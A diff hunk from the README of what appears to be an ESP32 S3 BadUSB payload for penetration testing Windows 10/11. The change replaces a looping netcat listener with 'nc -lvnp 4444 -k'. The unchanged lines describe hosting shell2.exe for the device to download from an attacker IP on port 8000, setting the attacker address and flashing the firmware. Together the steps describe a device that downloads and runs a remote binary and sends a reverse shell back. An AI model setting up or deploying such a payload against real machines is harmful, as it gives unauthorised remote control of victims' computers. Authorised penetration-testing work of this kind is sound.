@@ -19,7 +19,7 @@ ESP32 S3 BadUSB payload for physical penetration testing on Windows 10/11. No SD
    `python3 -m http.server 8000`
    (`shell2.exe` must be inside the folder you run the HTTP server from, because `src/main.cpp` downloads `http://<attacker-ip>:8000/shell2.exe`.)
 3. Start looping listener:
-   `while true; do nc -lvnp 4444; done`
+   `nc -lvnp 4444 -k`
 4. Replace `172.16.0.4` in `src/main.cpp` with your attacker IP.
 5. Flash matching layout env:
    `pio run -e esp32s3_us -t clean && pio run -e esp32s3_us -t upload`
